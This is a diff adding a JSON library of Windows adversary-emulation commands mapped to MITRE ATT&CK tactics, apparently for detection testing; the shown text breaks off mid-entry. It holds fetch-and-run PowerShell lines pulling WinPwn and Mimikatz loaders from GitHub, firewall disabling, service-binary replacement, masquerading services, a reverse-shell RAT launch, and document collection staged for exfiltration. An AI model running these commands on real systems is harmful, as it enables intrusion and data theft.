@@ -1,0 +1,587 @@
+[
+    {
+        "id": "4f7d21c9-ea31-4943-ad8a-efbbeeccdd7d",
+        "tactic": "resource-development",
+        "techniqueName": "Masquerading: Match Legitimate Name or Location",
+        "techniqueId": "T1036.005",
+        "name": "Planting Modified Sysinternals Utilities",
+        "command": "iwr -uri \"https://download.sysinternals.com/files/SysinternalsSuite.zip\" -outfile SysInternalsSuite.zip;\nExpand-Archive -Path SysInternalsSuite.zip -DestinationPath \"C:\\Users\\#{profile_user}\\Downloads\\SysInternalsSuite\" -Force;\n\nif (! $?) {\n  write-host \"Error moving files to #{profile_user}\\Downloads\";\n  exit 1;\n}\n\nMove-Item Modified-SysInternalsSuite.zip \"C:\\Users\\#{profile_user}\\Downloads\" -Force;\nExpand-Archive -LiteralPath \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite.zip\" -DestinationPath \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite\" -Force;\n\nif (! $?) {\n  write-host \"Error expanding files to #{profile_user}\\Downloads\";\n  exit 1;\n}\n\n$dir_exists=Test-Path -path \"C:\\Program Files\\SysInternalsSuite\";\nif ($dir_exists -eq $true) {\n  write-host \"[*] SysInternalsSuite folder exists within \\\"C:\\Program Files\\\", copying over payloads then removing folder from Downloads.\";\n  Move-Item -path \"C:\\Users\\#{profile_user}\\Downloads\\SysInternalsSuite\\\\*\" -Destination \"C:\\Program Files\\SysInternalsSuite\\\\\" -Force;\n  Move-Item -path \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite\\\\*\" -Destination \"C:\\Program Files\\SysInternalsSuite\\\\\" -Force;\n} else {\n  mkdir \"C:\\Program Files\\SysInternalsSuite\";\n  Copy-Item -Path \"C:\\Users\\#{profile_user}\\Downloads\\SysInternalsSuite\\\\*\" -Destination \"C:\\Program Files\\SysInternalsSuite\\\\\" -Force;\n  Copy-Item -Path \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite\\\\*\" -Destination \"C:\\Program Files\\SysInternalsSuite\\\\\" -Force;\n}\n\nif (test-path -path \"SysInternalsSuite.zip\") {\n  Remove-Item -path \"filesystem::SysInternalsSuite.zip\" -force;\n}\n\nif (test-path -path \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite.zip\" ) {\n  remove-item -path \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite.zip\" -force;\n}\n\nif (test-path -path \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite\") {\n  remove-item -path \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite\" -recurse -force;\n}\n\nif (test-path -path \"C:\\Users\\#{profile_user}\\Downloads\\SysInternalsSuite\") {\n  Remove-Item -path  \"C:\\Users\\#{profile_user}\\Downloads\\SysInternalsSuite\" -recurse -force;\n}\n\nSet-Location -path \"C:\\Program Files\\SysInternalsSuite\";\nif ($?) {\n  gci;\n  write-host \"[*] Successfully planted files\"\n} else {\n  write-host \"[!] Error downloading and planting modified system tools.\"\n}",
+        "description": "Uploading payloads masquerading as via modified SysInternalsSuite"
+    },
+    {
+        "id": "1fd9c83e1947cbaef3de0223d8a45740",
+        "tactic": "execution",
+        "techniqueName": "Native API",
+        "techniqueId": "T1106",
+        "name": "Run Shellcode via Syscall in Go",
+        "command": "$PathToAtomicsFolder\\T1106\\bin\\x64\\syscall.exe -debug",
+        "description": "Runs shellcode in the current running process via a syscall.\n\nSteps taken with this technique\n1. Allocate memory for the shellcode with VirtualAlloc setting the page permissions to Read/Write\n2. Use the RtlCopyMemory macro to copy the shellcode to the allocated memory space\n3. Change the memory page permissions to Execute/Read with VirtualProtect\n4. Use syscall to execute the entrypoint of the shellcode\n\n- PoC Credit: (https://github.com/Ne0nd0g/go-shellcode#syscall)\n"
+    },
+    {
+        "id": "2ca71106ee0aff2eda551bb6ed2b39e4",
+        "tactic": "execution",
+        "techniqueName": "Native API",
+        "techniqueId": "T1106",
+        "name": "WinPwn - Get SYSTEM shell - Bind System Shell using CreateProcess technique",
+        "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Get-System-Techniques/master/CreateProcess/Get-CreateProcessSystemBind.ps1')",
+        "description": "Get SYSTEM shell - Bind System Shell using CreateProcess technique via function of WinPwn"
+    },
+    {
+        "id": "b262964145fa55e27265e7caa89b1169",
+        "tactic": "execution",
+        "techniqueName": "Native API",
+        "techniqueId": "T1106",
+        "name": "WinPwn - Get SYSTEM shell - Pop System Shell using CreateProcess technique",
+        "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Get-System-Techniques/master/CreateProcess/Get-CreateProcessSystem.ps1')",
+        "description": "Get SYSTEM shell - Pop System Shell using CreateProcess technique via function of WinPwn"
+    },
+    {
+        "id": "52771610-2322-44cf-816b-a7df42b4c086",
+        "tactic": "persistence",
+        "techniqueName": "Create or Modify System Process: Windows Service",
+        "techniqueId": "T1543.003",
+        "name": "Replace a service binary with alternate binary",
+        "command": "$s = Get-Service -Name #{host.service.modifiable};\nif ($s.status -ne 'Stopped') { Stop-Service $s };\n$exe = (Get-ItemProperty -Path \"HKLM:\\System\\CurrentControlSet\\Services\\#{host.service.modifiable}\").ImagePath.split()[0];\n$path = (Resolve-Path $exe).Path;\nCopy-Item -Path $path -Destination ($path + \".saved\");\nCopy-Item -Path \"C:\\Windows\\System32\\snmptrap.exe\" -Destination $path",
+        "description": "This is an example technique. snmptrap.exe should be changed in the command\nbelow with the new desired service binary. Depending on the value of\nhost.service.modifiable this ability can damage the target system.\n"
+    },
+    {
+        "id": "0864a91a-ae17-1cce-8b89-d4f8f2854699",
+        "tactic": "persistence",
+        "techniqueName": "Scheduled Task/Job: Scheduled Task",
+        "techniqueId": "T1053.005",
+        "name": "Scheduled Task Persistence",
+        "command": "\"C:\\Windows\\System32\\schtasks.exe\" /create /tn \"#{task_name}\" /tr \"#{task_run}\" /sc #{schedule} /ru System",
+        "description": "FIN6 utilizes cmd to execute Scheduled Tasks"
+    },
+    {
+        "id": "eeffd7795c1a6eee8f164531ac80a0fd",
+        "tactic": "defense-evasion",
+        "techniqueName": "Impair Defenses: Disable or Modify System Firewall",
+        "techniqueId": "T1562.004",
+        "name": "Blackbit - Disable Windows Firewall using netsh firewall",
+        "command": "netsh firewall set opmode mode=disable",
+        "description": "An adversary tries to modify the windows firewall configuration using the deprecated netsh firewall command (command still works).     \n"
+    },
+    {
+        "id": "e510c5fd2f1ea418990fcf06775bc9b4",
+        "tactic": "defense-evasion",
+        "techniqueName": "Deobfuscate/Decode Files or Information",
+        "techniqueId": "T1140",
+        "name": "Certutil Rename and Decode",
+        "command": "copy %windir%\\system32\\certutil.exe %temp%\\tcm.tmp && %temp%\\tcm.tmp -encode C:\\Windows\\System32\\calc.exe %temp%\\T1140_calc2.txt && %temp%\\tcm.tmp -decode %temp%\\T1140_calc2.txt %temp%\\T1140_calc2_decoded.exe",
+        "description": "Rename certutil and decode a file. This is in reference to latest research by FireEye [here](https://www.fireeye.com/blog/threat-research/2018/09/apt10-targeting-japanese-corporations-using-updated-ttps.html)\n"
+    },
+    {
+        "id": "5ee8f6e61f16d103237c744080587e59",
+        "tactic": "defense-evasion",
+        "techniqueName": "Indicator Removal on Host: File Deletion",
+        "techniqueId": "T1070.004",
+        "name": "Clears Recycle bin via rd",
+        "command": "rd /s /q %systemdrive%\\$RECYCLE.BIN",
+        "description": "An adversary clears the recycle bin in the system partition using rd to remove traces of deleted files.\n[Reference](https://thedfirreport.com/2024/08/12/threat-actors-toolkit-leveraging-sliver-poshc2-batch-scripts/)\n"
+    },
+    {
+        "id": "1f0614ea5c4af6faf1b44570f5f22f8a",
+        "tactic": "defense-evasion",
+        "techniqueName": "Masquerading: Masquerade Task or Service",
+        "techniqueId": "T1036.004",
+        "name": "Creating W32Time similar named service using sc",
+        "command": "sc create win32times binPath= \"cmd /c start c:\\T1036.004_NonExistingScript.ps1\" && sc qc win32times",
+        "description": "Creating W32Time similar named service (win32times) using sc just like threat actor dubbed \"Operation Wocao\""
+    },
+    {
+        "id": "7de3d7b4922a7b996d8df36fb22bb118",
+        "tactic": "defense-evasion",
+        "techniqueName": "Masquerading: Masquerade Task or Service",
+        "techniqueId": "T1036.004",
+        "name": "Creating W32Time similar named service using schtasks",
+        "command": "schtasks /create /ru system /sc daily /tr \"cmd /c powershell.exe -ep bypass -file c:\\T1036.004_NonExistingScript.ps1\" /tn win32times /f && schtasks /query /tn win32times",
+        "description": "Creating W32Time similar named service (win32times) using schtasks just like threat actor dubbed \"Operation Wocao\""
+    },
+    {
+        "id": "5f844ac9-5f24-4196-a70d-17f0bd44a934",
+        "tactic": "defense-evasion",
+        "techniqueName": "Indicator Removal on Host: File Deletion",
+        "techniqueId": "T1070.004",
+        "name": "Deadman - Delete agent file",
+        "command": "$startupClass = Get-CimClass -ClassName Win32_ProcessStartup;\n$startupInfo = New-CimInstance -CimClass $startupClass -Property @{ShowWindow = 0} -ClientOnly;\n$processClass = Get-CimClass -ClassName Win32_Process;\nInvoke-CimMethod -CimClass $processClass -MethodName Create -Arguments @{\n    Commandline = 'cmd.exe /c \"timeout /nobreak /t 10 >nul 2>nul & del /f #{location}\"';\n    ProcessStartupInformation = [CimInstance]$startupInfo\n};",
+        "description": "Deadman ability to delete agent file after termination."
+    },
+    {
+        "id": "26c0843592bd870dab849c9f682b09da",
+        "tactic": "defense-evasion",
+        "techniqueName": "Deobfuscate/Decode Files or Information",
+        "techniqueId": "T1140",
+        "name": "Deobfuscate/Decode Files Or Information",
+        "command": "certutil -encode C:\\Windows\\System32\\calc.exe %temp%\\T1140_calc.txt && certutil -decode %temp%\\T1140_calc.txt %temp%\\T1140_calc_decoded.exe",
+        "description": "Encode/Decode executable\nUpon execution a file named T1140_calc_decoded.exe will be placed in the temp folder\n"
+    },
+    {
+        "id": "50cf48b9-2076-4efc-80f1-5b8f421ecae4",
+        "tactic": "defense-evasion",
+        "techniqueName": "Deobfuscate/Decode Files or Information",
+        "techniqueId": "T1140",
+        "name": "Execute 2nd Stage RAT",
+        "command": "Move-Item reverse.ps1 LanCradDriver.ps1;\npowershell.exe -ExecutionPolicy Bypass -NoExit -File LanCradDriver.ps1",
+        "description": "A PowerShell script is used to execute the staged 2nd stage RAT, which is a reverse Meterpreter shell"
+    },
+    {
+        "id": "986876c6024765475043100f9e080fc8",
+        "tactic": "defense-evasion",
+        "techniqueName": "Impair Defenses: Disable or Modify System Firewall",
+        "techniqueId": "T1562.004",
+        "name": "LockBit Black - Unusual Windows firewall registry modification -Powershell",
+        "command": "New-ItemProperty \"HKLM:\\SOFTWARE\\Policies\\Microsoft\\WindowsFirewall\\DomainProfile\" -Name EnableFirewall -PropertyType DWORD -Value 0 -Force; New-ItemProperty \"HKLM:\\SOFTWARE\\Policies\\Microsoft\\WindowsFirewall\\StandardProfile\" -Name EnableFirewall -PropertyType DWORD -Value 0 -Force",
+        "description": "An adversary tries to modify the windows firewall registry.\n"
+    },
+    {
+        "id": "029770bd7c3a403daeab3af692af0046",
+        "tactic": "defense-evasion",
+        "techniqueName": "Masquerading: Match Legitimate Name or Location",
+        "techniqueId": "T1036.005",
+        "name": "Masquerade as a built-in system executable",
+        "command": "Add-Type -TypeDefinition @'; public class Test {;     public static void Main(string[] args) {;         System.Console.WriteLine(\"tweet, tweet\");     }; }; '@ -OutputAssembly \"$Env:windir\\Temp\\svchost.exe\"; Start-Process -FilePath \"$Env:windir\\Temp\\svchost.exe\"",
+        "description": "Launch an executable that attempts to masquerade as a legitimate executable.\n"
+    },
+    {
+        "id": "d91962e6-cb75-4f29-b2ce-36db15415e40",
+        "tactic": "defense-evasion",
+        "techniqueName": "Indicator Removal on Host: File Deletion",
+        "techniqueId": "T1070.004",
+        "name": "Sandworm Cleanup Artifacts",
+        "command": "del /Q C:\\Windows\\System32\\oradump.exe C:\\Windows\\System32\\mslog.exe C:\\Windows\\System32\\mslog.txt",
+        "description": "Sandworm Team has used backdoors that can delete files used in an attack from an infected system.\n"
+    },
+    {
+        "id": "6c8eaaa4b636134a0fd013856c7455f7",
+        "tactic": "defense-evasion",
+        "techniqueName": "Impair Defenses: Disable or Modify System Firewall",
+        "techniqueId": "T1562.004",
+        "name": "Set a firewall rule using New-NetFirewallRule",
+        "command": "New-NetFirewallRule -DisplayName \"New rule\" -Direction \"Inbound\" -LocalPort \"21\" -Protocol \"TCP\" -Action \"allow\"",
+        "description": "This test will attempt to create a new inbound/outbound firewall rule using the New-NetFirewallRule commandlet."
+    },
+    {
+        "id": "a74bc239-a196-4f7e-8d5c-fe8c0266071c",
+        "tactic": "defense-evasion",
+        "techniqueName": "Process Injection: Dynamic-link Library Injection",
+        "techniqueId": "T1055.001",
+        "name": "Signed Binary Execution - odbcconf",
+        "command": "odbcconf.exe /S /A {REGSVR \"C:\\Users\\Public\\sandcat.dll\"}",
+        "description": "Leverage odbcconf for DLL injection"
+    },
+    {
+        "id": "a4b14c10-49aa-4ae4-b165-d5a37364fe62",
+        "tactic": "defense-evasion",
+        "techniqueName": "Masquerading: Match Legitimate Name or Location",
+        "techniqueId": "T1036.005",
+        "name": "Staging files for PowerShell module imports",
+        "command": "if (! $(test-path -path \"C:\\Program Files\\SysInternalsSuite\")) {\n  write-host \"[!] The path C:\\Program Files\\SysInternalsSuite does not exist. Execution has stopped.\";\n  exit 1;\n}\n\nSet-Location -path \"C:\\Program Files\\SysInternalsSuite\";\nif (test-path -path \".\\psversion.txt\" ) {\n  move-item .\\psversion.txt psversion.ps1 -Force;\n}\n  write-host \"[+] File psversion.ps1 staged to be imported.\"",
+        "description": "Renaming psversion.txt to psversion.txt to be imported"
+    },
+    {
+        "id": "e5b9d0bca6cc79cdb5706f3788548b4b",
+        "tactic": "defense-evasion",
+        "techniqueName": "Reflective Code Loading",
+        "techniqueId": "T1620",
+        "name": "WinPwn - Reflectively load Mimik@tz into memory",
+        "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'); mimiload -consoleoutput -noninteractive",
+        "description": "Reflectively load Mimik@tz into memory technique via function of WinPwn"
+    },
+    {
+        "id": "b5fe84fa9fb8216512867a039a61db20",
+        "tactic": "discovery",
+        "techniqueName": "Software Discovery",
+        "techniqueId": "T1518",
+        "name": "Applications Installed",
+        "command": "Get-ItemProperty HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\* | Select-Object DisplayName, DisplayVersion, Publisher, InstallDate | Format-Table -Autosize; Get-ItemProperty HKLM:\\Software\\Wow6432Node\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\* | Select-Object DisplayName, DisplayVersion, Publisher, InstallDate | Format-Table -Autosize",
+        "description": "Query the registry to determine software and versions installed on the system. Upon execution a table of\nsoftware name and version information will be displayed.\n"
+    },
+    {
+        "id": "ecde884c05a9ea36c1995dd1b3dd523d",
+        "tactic": "discovery",
+        "techniqueName": "Query Registry",
+        "techniqueId": "T1012",
+        "name": "Check Software Inventory Logging (SIL) status via Registry",
+        "command": "reg.exe query hklm\\software\\microsoft\\windows\\softwareinventorylogging /v collectionstate /reg:64",
+        "description": "Microsoft's Software Inventory Logging (SIL) collects information about software installed per host basis. Adversary can use such logs to passively \ncheck for existence of software of interest to them. Status of SIL can be checked via registry.\n[Reference](https://blog.talosintelligence.com/chinese-hacking-group-apt41-compromised-taiwanese-government-affiliated-research-institute-with-shadowpad-and-cobaltstrike-2/)\n"
+    },
+    {
+        "id": "2b5a72b1-01e4-48ae-98b0-2570a7894371",
+        "tactic": "discovery",
+        "techniqueName": "Software Discovery",
+        "techniqueId": "T1518",
+        "name": "Detect Software",
+        "command": ". .\\stepTwelve.ps1;\nsoftware;",
+        "description": "Detect software on host"
+    },
+    {
+        "id": "eba68ea18bc9ac93808fffbdcf7c3a3f",
+        "tactic": "discovery",
+        "techniqueName": "Process Discovery",
+        "techniqueId": "T1057",
+        "name": "Discover Specific Process - tasklist",
+        "command": "tasklist | findstr lsass",
+        "description": "Adversaries may use command line tools to discover specific processes in preparation of further attacks. \nExamples of this could be discovering the PID of lsass.exe to dump its memory or discovering whether specific security processes (e.g. AV or EDR) are running.\n"
+    },
+    {
+        "id": "638fb6bb-ba39-4285-93d1-7e4775b033a8",
+        "tactic": "discovery",
+        "techniqueName": "System Network Connections Discovery",
+        "techniqueId": "T1049",
+        "name": "Find System Network Connections",
+        "command": "netstat -anto;\nGet-NetTCPConnection",
+        "description": "Find System Network Connections"
+    },
+    {
+        "id": "c0da588f-79f0-4263-8998-7496b1a40596",
+        "tactic": "discovery",
+        "techniqueName": "System Owner/User Discovery",
+        "techniqueId": "T1033",
+        "name": "Identify active user",
+        "command": "$env:username",
+        "description": "Find user running agent"
+    },
+    {
+        "id": "feaced8f-f43f-452a-9500-a5219488abb8",
+        "tactic": "discovery",
+        "techniqueName": "Account Discovery: Local Account",
+        "techniqueId": "T1087.001",
+        "name": "Identify local users",
+        "command": "Get-WmiObject -Class Win32_UserAccount",
+        "description": "Identify all local users"
+    },
+    {
+        "id": "88378065-bedf-46b9-a8b7-bc5897f4abcb",
+        "tactic": "discovery",
+        "techniqueName": "System Owner/User Discovery",
+        "techniqueId": "T1033",
+        "name": "OilRig Execute VBS payload to collect username",
+        "command": "cscript /nologo username.vbs",
+        "description": "Executes the payload to collect the username of the victim machine. \n"
+    },
+    {
+        "id": "821fd81e-2086-4ea6-b792-fb9e044e2323",
+        "tactic": "discovery",
+        "techniqueName": "Account Discovery: Local Account",
+        "techniqueId": "T1087.001",
+        "name": "OilRig Local Account Discovery",
+        "command": "net user",
+        "description": "Enumerate user accounts"
+    },
+    {
+        "id": "691d489fe77afbfe8646419fce6759fd",
+        "tactic": "discovery",
+        "techniqueName": "Query Registry",
+        "techniqueId": "T1012",
+        "name": "Query Registry with Powershell cmdlets",
+        "command": "Get-Item -Path \"HKLM:SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows\"; Get-ChildItem -Path \"HKLM:SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\\" | findstr Windows; Get-Item -Path \"HKLM:Software\\Microsoft\\Windows\\CurrentVersion\\RunServicesOnce\"; Get-Item -Path \"HKCU:Software\\Microsoft\\Windows\\CurrentVersion\\RunServicesOnce\"; Get-Item -Path \"HKLM:Software\\Microsoft\\Windows\\CurrentVersion\\RunServices\"; Get-Item -Path \"HKCU:Software\\Microsoft\\Windows\\CurrentVersion\\RunServices\"; Get-Item -Path \"HKLM:SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Notify\"; Get-Item -Path \"HKLM:Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Userinit\"; Get-Item -Path \"HKCU:Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\\\Shell\"; Get-Item -Path \"HKLM:Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\\\Shell\"; Get-Item -Path \"HKLM:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\ShellServiceObjectDelayLoad\"; Get-Item -Path \"HKLM:Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce\"; Get-Item -Path \"HKLM:Software\\Microsoft\\Windows\\CurrentVersion\\RunOnceEx\"; Get-Item -Path \"HKLM:Software\\Microsoft\\Windows\\CurrentVersion\\Run\"; Get-Item -Path \"HKCU:Software\\Microsoft\\Windows\\CurrentVersion\\Run\"; Get-Item -Path \"HKCU:Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce\"; Get-Item -Path \"HKLM:Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run\"; Get-Item -Path \"HKCU:Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run\"; Get-ChildItem -Path \"HKLM:system\\currentcontrolset\\services\" ; Get-Item -Path \"HKLM:Software\\Microsoft\\Windows\\CurrentVersion\\Run\"; Get-Item -Path \"HKLM:SYSTEM\\CurrentControlSet\\Control\\SafeBoot\"; Get-ChildItem -Path \"HKLM:SOFTWARE\\Microsoft\\Active Setup\\Installed Components\"; Get-ChildItem -Path \"HKLM:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Group Policy\\Scripts\\Startup\"",
+        "description": "Query Windows Registry with Powershell cmdlets, i.e., Get-Item and Get-ChildItem. The results from above can also be achieved with Get-Item and Get-ChildItem.\nUnlike using \"reg query\" which then executes reg.exe, using cmdlets won't generate new processes, which may evade detection systems monitoring process generation. \n"
+    },
+    {
+        "id": "75a01bc41125454eef7ac0f1c5fdcd64",
+        "tactic": "discovery",
+        "techniqueName": "Query Registry",
+        "techniqueId": "T1012",
+        "name": "Reg query for AlwaysInstallElevated status",
+        "command": "reg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated && reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
+        "description": "The reg query commands allows to check the status of the AlwaysInstallElevated registry key for both the user and the machine. If both queries return a value of 0x1, then AlwaysInstallElevated is enabled for both user and machine thus allowing a regular user to install a Microsoft Windows Installer package with system level privileges. This can be abused by an attacker to escalate privileges in the host to SYSTEM level."
+    },
+    {
+        "id": "e870a202-354f-4214-82e6-c5f88cb33b65",
+        "tactic": "discovery",
+        "techniqueName": "System Owner/User Discovery",
+        "techniqueId": "T1033",
+        "name": "Sandworm Windows Discovery - Current User",
+        "command": "whoami.exe",
+        "description": "Sandworm Team has collected the username from a compromised host.\n"
+    },
+    {
+        "id": "73decaa1-5ba3-4739-812d-633929a158fd",
+        "tactic": "discovery",
+        "techniqueName": "System Network Connections Discovery",
+        "techniqueId": "T1049",
+        "name": "Sandworm Windows Discovery - List RDP Connections",
+        "command": "netstat -ano | findstr 3389",
+        "description": "Sandworm Team had gathered user, IP address, and server data related to RDP sessions on a compromised host.\n"
+    },
+    {
+        "id": "5a39d7ed-45c9-4a79-b581-e5fb99e24f65",
+        "tactic": "discovery",
+        "techniqueName": "Process Discovery",
+        "techniqueId": "T1057",
+        "name": "System processes",
+        "command": "Get-Process",
+        "description": "Identify system processes"
+    },
+    {
+        "id": "53e87d17-b904-4739-92f0-4b5169d9a1d4",
+        "tactic": "discovery",
+        "techniqueName": "Account Discovery: Local Account",
+        "techniqueId": "T1087.001",
+        "name": "TrickBot Local Account Discovery",
+        "command": "net user >> discovery.txt",
+        "description": "Wizard Spider uses TrickBot to collect the local users of the system.\n"
+    },
+    {
+        "id": "aa1b8eef-2c76-4184-b7a7-2b5c175e49f6",
+        "tactic": "discovery",
+        "techniqueName": "System Network Connections Discovery",
+        "techniqueId": "T1049",
+        "name": "TrickBot System Network Connections Discovery",
+        "command": "netstat -tan",
+        "description": "Wizard Spider uses TrickBot to obtain the network connection information from the victim\u2019s machine.\n"
+    },
+    {
+        "id": "c7d8c48bfbf44fdbf5688987f49d69f2",
+        "tactic": "discovery",
+        "techniqueName": "Software Discovery",
+        "techniqueId": "T1518",
+        "name": "WinPwn - DotNet",
+        "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'); dotnet -consoleoutput -noninteractive",
+        "description": "Search for .NET Service-Binaries on this system via winpwn dotnet function of WinPwn."
+    },
+    {
+        "id": "8495696b0a75577de442ba54bef343c1",
+        "tactic": "collection",
+        "techniqueName": "Automated Collection",
+        "techniqueId": "T1119",
+        "name": "Automated Collection Command Prompt",
+        "command": "mkdir %temp%\\T1119_command_prompt_collection >nul 2>&1 && dir c: /b /s .docx | findstr /e .docx && for /R c:\\ %f in (*.docx) do copy /Y %f %temp%\\T1119_command_prompt_collection",
+        "description": "Automated Collection. Upon execution, check the users temp directory (%temp%) for the folder T1119_command_prompt_collection\nto see what was collected.\n"
+    },
+    {
+        "id": "fc231955-774f-442c-ac0e-e74dfda50c5c",
+        "tactic": "collection",
+        "techniqueName": "Data from Local System",
+        "techniqueId": "T1005",
+        "name": "Collect Files & Compress Collection",
+        "command": "try{\n  if (!(test-path -path \"C:\\Windows\\Temp\\WindowsParentalControlMigration\" -ErrorAction Stop)) {\n    New-Item -Path \"C:\\Windows\\temp\\\" -Name \"WindowsParentalControlMigration\" -ItemType \"directory\" -force;\n  }\n} catch {\n  write-host \"[!] Access is denied. Manually browse to C:\\Windows\\Temp via Explorer and accept prompt\";\n  exit 1;\n}\n\nif (! (test-path -path \"C:\\Users\\#{profile_user_day2}\\Documents\\MITRE-ATTACK-EVALS.HTML\")) {\n  write-host \"[!] Error, MITRE-ATTACK-EVALS.HTML was not found.\";\n  exit 1;\n}\nCopy-Item \"C:\\Users\\#{profile_user_day2}\\Documents\\MITRE-ATTACK-EVALS.HTML\" -Destination \"C:\\Windows\\Temp\\WindowsParentalControlMigration\" -force;\n. .\\stepSeventeen_zip.ps1;\nzip C:\\Windows\\Temp\\WindowsParentalControlMigration.tmp C:\\Windows\\Temp\\WindowsParentalControlMigration;\nif ($?) {\n  write-host \"[+] Documents successfully staged for collection.\";\n}",
+        "description": "Collect a specific document from a target machine."
+    },
+    {
+        "id": "8cd2639cb742872b58a2356909628376",
+        "tactic": "collection",
+        "techniqueName": "Archive Collected Data",
+        "techniqueId": "T1560",
+        "name": "Compress Data for Exfiltration With PowerShell",
+        "command": "dir $env:USERPROFILE -Recurse | Compress-Archive -DestinationPath $env:USERPROFILE\\T1560-data-ps.zip",
+        "description": "An adversary may compress data (e.g., sensitive documents) that is collected prior to exfiltration.\nWhen the test completes you should find the files from the $env:USERPROFILE directory compressed in a file called T1560-data-ps.zip in the $env:USERPROFILE directory \n"
+    },
+    {
+        "id": "90c2efaa-8205-480d-8bb6-61d90dbaf81b",
+        "tactic": "collection",
+        "techniqueName": "Data from Local System",
+        "techniqueId": "T1005",
+        "name": "Find files",
+        "command": "Get-ChildItem C:\\Users -Recurse -Include *.#{file.sensitive.extension} -ErrorAction 'SilentlyContinue' | foreach {$_.FullName} | Select-Object -first 5;\nexit 0;",
+        "description": "Locate files deemed sensitive"
+    },
+    {
+        "id": "7121cdf93b951311be9d7078c602efdc",
+        "tactic": "collection",
+        "techniqueName": "Automated Collection",
+        "techniqueId": "T1119",
+        "name": "Recon information for export with Command Prompt",
+        "command": "sc query type=service > %TEMP%\\T1119_1.txt && doskey /history > %TEMP%\\T1119_2.txt && wmic process list > %TEMP%\\T1119_3.txt && tree C:\\AtomicRedTeam\\atomics > %TEMP%\\T1119_4.txt",
+        "description": "collect information for exfiltration. Upon execution, check the users temp directory (%temp%) for files T1119_*.txt\nto see what was collected.\n"
+    },
+    {
+        "id": "344e7eaf650763e0d3e9f02e62c1cf4b",
+        "tactic": "collection",
+        "techniqueName": "Automated Collection",
+        "techniqueId": "T1119",
+        "name": "Recon information for export with PowerShell",
+        "command": "Get-Service > $env:TEMP\\T1119_1.txt; Get-ChildItem Env: > $env:TEMP\\T1119_2.txt; Get-Process > $env:TEMP\\T1119_3.txt",
+        "description": "collect information for exfiltration. Upon execution, check the users temp directory (%temp%) for files T1119_*.txt\nto see what was collected.\n"
+    },
+    {
+        "id": "b4fa6d2e-ed9c-4a86-81aa-19331983fe0d",
+        "tactic": "collection",
+        "techniqueName": "Local Data Staging",
+        "techniqueId": "T1074.001",
+        "name": "Recycle Bin Staging",
+        "command": "copy #{copy_filename} \"C:\\$Recycle.Bin\\\"",
+        "description": "menuPass actors are thought to have staged archives in the Recycle Bin for exfiltration."
+    },
+    {
+        "id": "3db695e5387d0fd3bb4e53c330814b7f",
+        "tactic": "collection",
+        "techniqueName": "Data from Local System",
+        "techniqueId": "T1005",
+        "name": "Search files of interest and save them to a single zip file (Windows)",
+        "command": "$startingDirectory = \"C:\\Users\"; $outputZip = \"PathToAtomicsFolder\\..\\ExternalPayloads\\T1005\"; $fileExtensionsString = \".doc, .docx, .txt\" ; $fileExtensions = $fileExtensionsString -split \", \"; New-Item -Type Directory $outputZip -ErrorAction Ignore -Force | Out-Null; Function Search-Files {;   param (;     [string]$directory;   );   $files = Get-ChildItem -Path $directory -File -Recurse | Where-Object {;     $fileExtensions -contains $_.Extension.ToLower();   };   return $files; }; $foundFiles = Search-Files -directory $startingDirectory; if ($foundFiles.Count -gt 0) {;   $foundFilePaths = $foundFiles.FullName;   Compress-Archive -Path $foundFilePaths -DestinationPath \"$outputZip\\data.zip\";   Write-Host \"Zip file created: $outputZip\\data.zip\";   } else {;       Write-Host \"No files found with the specified extensions.\";   }",
+        "description": "This test searches for files of certain extensions and saves them to a single zip file prior to extraction.                              \n"
+    },
+    {
+        "id": "4382d53f0f53399e72c728d019fffd77",
+        "tactic": "collection",
+        "techniqueName": "Data Staged: Local Data Staging",
+        "techniqueId": "T1074.001",
+        "name": "Stage data from Discovery.bat",
+        "command": "Invoke-WebRequest \"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1074.001/src/Discovery.bat\" -OutFile $env:TEMP\\discovery.bat",
+        "description": "Utilize powershell to download discovery.bat and save to a local file. This emulates an attacker downloading data collection tools onto the host. Upon execution,\nverify that the file is saved in the temp directory.\n"
+    },
+    {
+        "id": "cc191baa-7472-4386-a2f4-42f203f1acfd",
+        "tactic": "collection",
+        "techniqueName": "Process Discovery",
+        "techniqueId": "T1057",
+        "name": "SysInternals PSTool Process Discovery",
